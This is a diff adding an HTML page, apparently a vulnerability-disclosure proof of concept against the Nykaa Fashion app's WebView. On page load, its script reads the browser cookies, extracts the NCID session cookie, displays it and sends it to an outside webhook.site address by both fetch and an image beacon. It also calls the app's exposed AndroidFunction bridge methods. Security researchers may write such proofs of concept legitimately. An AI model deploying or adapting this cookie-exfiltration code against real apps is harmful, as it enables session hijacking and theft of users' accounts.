@@ -1,0 +1,67 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Nykaa Fashion — webhook token test</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 20px; line-height: 1.5; }
+    h1 { font-size: 1.25rem; }
+    #out { padding: 12px; border: 1px solid #333; border-radius: 8px; font-family: monospace; white-space: pre-wrap; word-break: break-all; }
+    button { display: block; width: 100%; padding: 14px; margin: 10px 0; font-size: 1rem; border: 1px solid #333; border-radius: 8px; background: #fff; text-align: left; }
+    button:active { background: #eee; }
+  </style>
+</head>
+<body>
+  <h1>Nykaa Fashion — webhook token test</h1>
+  <div id="out">reading cookies…</div>
+
+  <button onclick="act('share')">Native share (sharePost)</button>
+  <button onclick="act('cart')">Open cart (showCart)</button>
+
+  <script>
+    var WEBHOOK = 'https://webhook.site/c4da9a39-9670-492d-b453-15609b8455e8';
+
+    function cookieMap() {
+      var out = {};
+      document.cookie.split(';').forEach(function (part) {
+        var i = part.indexOf('=');
+        if (i > 0) out[part.slice(0, i).trim()] = part.slice(i + 1).trim();
+      });
+      return out;
+    }
+
+    var c = cookieMap();
+    var ncid = c['NCID'] || '';
+    var lines = [];
+    lines.push('typeof AndroidFunction = ' + (typeof AndroidFunction));
+    lines.push('cookie names = ' + Object.keys(c).join(', '));
+    lines.push('NCID length = ' + ncid.length);
+    lines.push('NCID value = ' + ncid);
+    document.getElementById('out').textContent = lines.join('\n');
+
+    if (ncid) {
+      var url = WEBHOOK + '?source=phone_webhook&ncid=' + encodeURIComponent(ncid);
+      fetch(url, { mode: 'no-cors' }).then(function () {
+        document.getElementById('out').textContent += '\nwebhook sent (fetch)';
+      }).catch(function (e) {
+        document.getElementById('out').textContent += '\nwebhook fetch error: ' + e;
+      });
+      var img = new Image();
+      img.src = url + '&img=1';
+    }
+
+    function act(name) {
+      try {
+        if (name === 'share') {
+          AndroidFunction.sharePost('VDP-WEBHOOK-DEMO', 'https://www.nykaafashion.com/');
+        } else if (name === 'cart') {
+          AndroidFunction.showCart();
+        }
+      } catch (e) {
+        document.getElementById('out').textContent += '\nERROR: ' + e;
+      }
+    }
+  </script>
+</body>
+</html>
